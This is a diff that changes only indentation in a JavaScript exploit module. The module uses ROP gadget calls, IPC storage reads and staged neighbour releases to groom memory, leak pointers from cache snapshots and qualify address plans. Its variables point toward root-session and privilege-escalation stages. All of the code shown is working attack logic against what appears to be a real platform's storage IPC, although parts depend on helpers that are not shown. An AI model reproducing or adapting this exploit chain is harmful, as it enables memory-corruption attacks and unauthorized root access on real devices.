@@ -1,26 +1,26 @@
 import coreRuntime, {waitMs} from "../runtime.mjs";
 
 const {
-  CachePlan,
-  GADGET_MEMSET,
-  allocPage,
-  call_rop,
-  closeHandle,
-  hex32,
-  ipcStorageGetSize,
-  ipcStorageRead,
-  openContentStorage,
-  read64
+    CachePlan,
+    GADGET_MEMSET,
+    allocPage,
+    call_rop,
+    closeHandle,
+    hex32,
+    ipcStorageGetSize,
+    ipcStorageRead,
+    openContentStorage,
+    read64
 } = coreRuntime;
 
 // ── Address discovery (S15–S19) ─────────────────────────────────────────────
 
 export async function prepareReleaseNeighbors({
-  config,
-  candidateHandle,
-  aliasInstalled,
-  copyStepsCompleted,
-  rootSession
+    config,
+    candidateHandle,
+    aliasInstalled,
+    copyStepsCompleted,
+    rootSession
 }) {
     // This is a sampling cap, not a required count. Keep all successfully
     // opened/primed handles if a later allocation fails; callers can proceed
@@ -55,7 +55,7 @@ export async function prepareReleaseNeighbors({
         var primeOk = true;
         for (var pi = 0; pi < PRIME_BLOCKS; pi++) {
             var er = ipcStorageRead(eh, pi * config.CONTROL_SIZE, 16,
-                extraPrimeBuf);
+                                    extraPrimeBuf);
 
             if (er.error !== 0) {
                 failureReason = "prime-read-failed-at-" + (ei + 1);
@@ -78,10 +78,10 @@ export async function prepareReleaseNeighbors({
 }
 
 export async function captureReleaseBaseline({
-  config,
-  candidateHandle,
-  primeHex,
-  helpers
+    config,
+    candidateHandle,
+    primeHex,
+    helpers
 }) {
     // S16: Capture the initial cache window before closing any neighbor.
     const previousBuffer = allocPage(config.CACHE_READ_SIZE + 0x2000);
@@ -91,9 +91,9 @@ export async function captureReleaseBaseline({
     // accepts copied byte arrays; materializing two MiB per release round
     // would add millions of read8 calls to this already-qualified sweep.
     call_rop(GADGET_MEMSET, previousBuffer, 0xA5n,
-        BigInt(config.CACHE_READ_SIZE));
+             BigInt(config.CACHE_READ_SIZE));
     var read0 = ipcStorageRead(candidateHandle, config.ALIAS_OFFSET,
-        config.CACHE_READ_SIZE, previousBuffer);
+                               config.CACHE_READ_SIZE, previousBuffer);
 
     var prevEnd = 0;
     var prefix0 = "unread";
@@ -105,8 +105,7 @@ export async function captureReleaseBaseline({
         prefix0Ok = prefix0 === primeHex;
 
         prevEnd = config.CACHE_READ_SIZE;
-        var last0 = helpers.readHexBytes(
-            previousBuffer + BigInt(config.CACHE_READ_SIZE - 16), 16);
+        var last0 = helpers.readHexBytes(previousBuffer + BigInt(config.CACHE_READ_SIZE - 16), 16);
 
         if (last0 === "a5a5a5a5a5a5a5a5a5a5a5a5a5a5a5a5") {
             var lo = config.CONTROL_SIZE, hi = config.CACHE_READ_SIZE;
@@ -115,8 +114,8 @@ export async function captureReleaseBaseline({
 
                 if (read64(previousBuffer + BigInt(mid)) ===
                     0xA5A5A5A5A5A5A5A5n) {
-                        hi = mid;
-                    } else {
+                    hi = mid;
+                } else {
                     lo = mid + 8;
                 }
             }
@@ -136,8 +135,7 @@ function scanSnapshotChanges(bufPrev, bufCur, prevEnd, config, primeHex, helpers
     var prefixN = helpers.readHexBytes(bufCur, 16);
     var prefixNOk = prefixN === primeHex;
     var curEnd = config.CACHE_READ_SIZE;
-    var lastN = helpers.readHexBytes(
-        bufCur + BigInt(config.CACHE_READ_SIZE - 16), 16);
+    var lastN = helpers.readHexBytes(bufCur + BigInt(config.CACHE_READ_SIZE - 16), 16);
 
     if (lastN === "a5a5a5a5a5a5a5a5a5a5a5a5a5a5a5a5") {
         var lo = config.CONTROL_SIZE, hi = config.CACHE_READ_SIZE;
@@ -146,8 +144,8 @@ function scanSnapshotChanges(bufPrev, bufCur, prevEnd, config, primeHex, helpers
 
             if (read64(bufCur + BigInt(mid)) ===
                 0xA5A5A5A5A5A5A5A5n) {
-                    hi = mid;
-                } else {
+                hi = mid;
+            } else {
                 lo = mid + 8;
             }
         }
@@ -229,16 +227,16 @@ function scanSnapshotChanges(bufPrev, bufCur, prevEnd, config, primeHex, helpers
     }
 
     return {prefixOk: prefixNOk, prefix: prefixN, curEnd, blockCount,
-            changed, clCount, candidates};
+        changed, clCount, candidates};
 }
 
 export async function releaseNeighborsAndFindPointers({
-  config,
-  candidateHandle,
-  primeHex,
-  extraStorages,
-  baseline,
-  helpers
+    config,
+    candidateHandle,
+    primeHex,
+    extraStorages,
+    baseline,
+    helpers
 }) {
     // S17: Close neighbors one at a time and compare each new snapshot with
     // the previous one. Keep the original worker handles open for later waves.
@@ -278,9 +276,9 @@ export async function releaseNeighborsAndFindPointers({
             }
 
             call_rop(GADGET_MEMSET, bufCur, 0xA5n,
-                BigInt(config.CACHE_READ_SIZE));
+                     BigInt(config.CACHE_READ_SIZE));
             var readN = ipcStorageRead(candidateHandle, config.ALIAS_OFFSET,
-                config.CACHE_READ_SIZE, bufCur);
+                                       config.CACHE_READ_SIZE, bufCur);
 
             if (readN.error !== 0) {
                 stopReason = "snapshot-read-failed";
@@ -289,7 +287,7 @@ export async function releaseNeighborsAndFindPointers({
             }
 
             var scan = scanSnapshotChanges(bufPrev, bufCur, prevEnd, config,
-                primeHex, helpers, {round: ri + 1, name: nb.name});
+                                           primeHex, helpers, {round: ri + 1, name: nb.name});
             for (var ci = 0; ci < scan.candidates.length; ci++) {
                 pointerCandidates.push(scan.candidates[ci]);
             }
@@ -312,9 +310,9 @@ export async function releaseNeighborsAndFindPointers({
             await waitMs(10);
 
             call_rop(GADGET_MEMSET, bufCur, 0xA5n,
-                BigInt(config.CACHE_READ_SIZE));
+                     BigInt(config.CACHE_READ_SIZE));
             var readM = ipcStorageRead(candidateHandle, config.ALIAS_OFFSET,
-                config.CACHE_READ_SIZE, bufCur);
+                                       config.CACHE_READ_SIZE, bufCur);
 
             if (readM.error !== 0) {
                 stopReason = "monitor-snapshot-read-failed";
@@ -323,8 +321,8 @@ export async function releaseNeighborsAndFindPointers({
             }
 
             var mscan = scanSnapshotChanges(bufPrev, bufCur, prevEnd, config,
-                primeHex, helpers,
-                {round: releaseRounds + mi + 1, name: "monitor" + mi});
+                                            primeHex, helpers,
+                                            {round: releaseRounds + mi + 1, name: "monitor" + mi});
             for (var mci = 0; mci < mscan.candidates.length; mci++) {
                 pointerCandidates.push(mscan.candidates[mci]);
             }
@@ -362,40 +360,40 @@ export async function releaseNeighborsAndFindPointers({
 }
 
 export async function qualifyAddressPlan({
-  config,
-  helpers,
-  addressCopy,
-  aliasInstalled,
-  candidateHandle,
-  collectTimingProfile = false,
-  reportProgress = null,
-  shouldStop = null,
-  pointerCandidates,
-  primeHex,
-  rootSession,
-  savedHandle,
-  storageHandle,
+    config,
+    helpers,
+    addressCopy,
+    aliasInstalled,
+    candidateHandle,
+    collectTimingProfile = false,
+    reportProgress = null,
+    shouldStop = null,
+    pointerCandidates,
+    primeHex,
+    rootSession,
+    savedHandle,
+    storageHandle,
 }) {
-  let addressPlan = null;
-  let addressReadVerified = false;
-  let metadataAnchorChecks = 0;
-  let metadataPageChecks = 0;
-  let metadataPageProbes = 0;
-  let rootCandidateScans = 0;
-  let rootPidRead = false;
-  let verifiedIdentityTargets = null;
-  let domainSession = null;
-  let rootCandidateRetryable = false;
-  let rootStageVerified = false;
-  let selectedAddressCandidate = null;
-  let addressFailureReason = null;
-  let addressFailureDetail = null;
-  let changedLinkCandidates = 0;
-  let validAddressPlans = 0;
-  let addressAliasRequalified = null;
-  let bucketPeriodQualified = null;
-  let storageSizeError = null;
-  const timingProfile = collectTimingProfile ? Object.create(null) : null;
+    let addressPlan = null;
+    let addressReadVerified = false;
+    let metadataAnchorChecks = 0;
+    let metadataPageChecks = 0;
+    let metadataPageProbes = 0;
+    let rootCandidateScans = 0;
+    let rootPidRead = false;
+    let verifiedIdentityTargets = null;
+    let domainSession = null;
+    let rootCandidateRetryable = false;
+    let rootStageVerified = false;
+    let selectedAddressCandidate = null;
+    let addressFailureReason = null;
+    let addressFailureDetail = null;
+    let changedLinkCandidates = 0;
+    let validAddressPlans = 0;
+    let addressAliasRequalified = null;
+    let bucketPeriodQualified = null;
+    let storageSizeError = null;
+    const timingProfile = collectTimingProfile ? Object.create(null) : null;
     // S18: Address-plan read qualification (no target write).
     var addressCandidatesTested = 0;
 
@@ -463,15 +461,13 @@ export async function qualifyAddressPlan({
                 for (var kp = 0; kp < knownPointers.length; kp++) {
                     var candidatePlan = null;
                     try {
-                        candidatePlan = CachePlan.buildLowerWindowPlan(
-                            Number(knownPointers[kp].target), sizeReply.size,
-                            0x28000, allPointerTargets);
+                        candidatePlan = CachePlan.buildLowerWindowPlan(Number(knownPointers[kp].target), sizeReply.size,
+                                                                       0x28000, allPointerTargets);
                     } catch {
                         continue;
                     }
 
-                    var encodingControl = helpers.checkAddressHeaderEncoding(
-                        candidatePlan.bytes, {savedHandle});
+                    var encodingControl = helpers.checkAddressHeaderEncoding(candidatePlan.bytes, {savedHandle});
 
                     if (!encodingControl.ok) {
                         continue;
@@ -491,7 +487,7 @@ export async function qualifyAddressPlan({
                     addressPlan = candidatePlans[0].plan;
                     var aliasRecheckBuf = allocPage(0x1000);
                     var aliasRecheck = ipcStorageRead(candidateHandle,
-                        config.ALIAS_OFFSET, 16, aliasRecheckBuf);
+                                                      config.ALIAS_OFFSET, 16, aliasRecheckBuf);
                     var aliasRequalified = aliasRecheck.error === 0 &&
                         helpers.readHexBytes(aliasRecheckBuf, 16) === primeHex;
                     addressAliasRequalified = aliasRequalified;
@@ -535,11 +531,10 @@ export async function qualifyAddressPlan({
                             candidatePlans.length;
 
                         var addressReadStartedAt = collectTimingProfile ? Date.now() : 0;
-                        var candidateResult = await helpers.verifyAddressCandidate(
-                            addressPlan, addressLabel, ai + 1, {
-                                config, addressPlan, candidateHandle, storageHandle,
-                                addressCopy, shouldStop
-                            });
+                        var candidateResult = await helpers.verifyAddressCandidate(addressPlan, addressLabel, ai + 1, {
+                            config, addressPlan, candidateHandle, storageHandle,
+                            addressCopy, shouldStop
+                        });
 
                         if (collectTimingProfile) {
                             timingProfile.addressReads =
@@ -563,9 +558,9 @@ export async function qualifyAddressPlan({
                             var metadataStartedAt = collectTimingProfile ? Date.now() : 0;
                             var metadataDiscovery =
                                 await helpers.discoverMetadataAnchors(addressPlan,
-                                    addressLabel, {config, addressPlan,
-                                        candidateHandle, metadataAnchorChecks,
-                                        reportProgress});
+                                                                      addressLabel, {config, addressPlan,
+                                                                          candidateHandle, metadataAnchorChecks,
+                                                                          reportProgress});
 
                             if (collectTimingProfile) {
                                 timingProfile.metadata =
@@ -618,14 +613,13 @@ export async function qualifyAddressPlan({
                                 var metadataAnchor = metadataDiscovery.anchors[mi];
                                 metadataPageProbes++;
                                 var pageStartedAt = collectTimingProfile ? Date.now() : 0;
-                                var metadataPageResult = await helpers.qualifyMetadataPage(
-                                    metadataAnchor, addressLabel + " page " +
+                                var metadataPageResult = await helpers.qualifyMetadataPage(metadataAnchor, addressLabel + " page " +
                                         (mi + 1) + "/" + metadataDiscovery.anchors.length,
-                                    allPointerTargets, {
-                                        config, addressPlan, metadataPageProbes,
-                                        storageHandle, candidateHandle, savedHandle,
-                                        addressCopy, shouldStop
-                                    });
+                                                                                           allPointerTargets, {
+                                                                                               config, addressPlan, metadataPageProbes,
+                                                                                               storageHandle, candidateHandle, savedHandle,
+                                                                                               addressCopy, shouldStop
+                                                                                           });
 
                                 if (collectTimingProfile) {
                                     timingProfile.pages = (timingProfile.pages || 0) +
@@ -806,12 +800,12 @@ export async function qualifyAddressPlan({
         addressFailureDetail = null;
     }
 
-  return {ok: true, addressCopy, addressPlan, addressReadVerified,
-      addressCandidatesTested, changedLinkCandidates, validAddressPlans,
-      addressAliasRequalified, bucketPeriodQualified, storageSizeError,
-      addressFailureReason, addressFailureDetail,
-      metadataAnchorChecks, metadataPageChecks,
-      metadataPageProbes, rootCandidateRetryable, rootCandidateScans,
-      rootPidRead, rootStageVerified, selectedAddressCandidate, domainSession,
-      verifiedIdentityTargets, timingProfile};
+    return {ok: true, addressCopy, addressPlan, addressReadVerified,
+        addressCandidatesTested, changedLinkCandidates, validAddressPlans,
+        addressAliasRequalified, bucketPeriodQualified, storageSizeError,
+        addressFailureReason, addressFailureDetail,
+        metadataAnchorChecks, metadataPageChecks,
+        metadataPageProbes, rootCandidateRetryable, rootCandidateScans,
+        rootPidRead, rootStageVerified, selectedAddressCandidate, domainSession,
+        verifiedIdentityTargets, timingProfile};
 }
